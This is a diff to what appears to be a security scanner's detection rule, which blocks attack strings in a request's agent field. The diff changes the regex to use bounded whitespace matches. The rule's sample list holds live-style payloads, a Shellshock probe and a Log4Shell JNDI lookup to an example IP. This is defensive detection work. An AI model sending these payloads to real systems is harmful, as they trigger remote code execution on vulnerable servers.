@@ -4,7 +4,7 @@ title_es = "Ataque escondido en el nombre del programa"
 family = "attack-command"
 action = "block"
 field = "agent"
-pattern = '''\(\)\s*\{\s*:?\s*;\s*\}\s*;|\$\{(jndi|\$\{|env:|lower:)|<\?php\s|<script[\s>]'''
+pattern = '''\(\)\s{0,20}\{\s{0,20}(?::\s{0,20})?;\s{0,20}\}\s{0,20};|\$\{(jndi|\$\{|env:|lower:)|<\?php\s|<script[\s>]'''
 detects = [
   '''() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;''',
   '''${jndi:ldap://203.0.113.5/a}''',
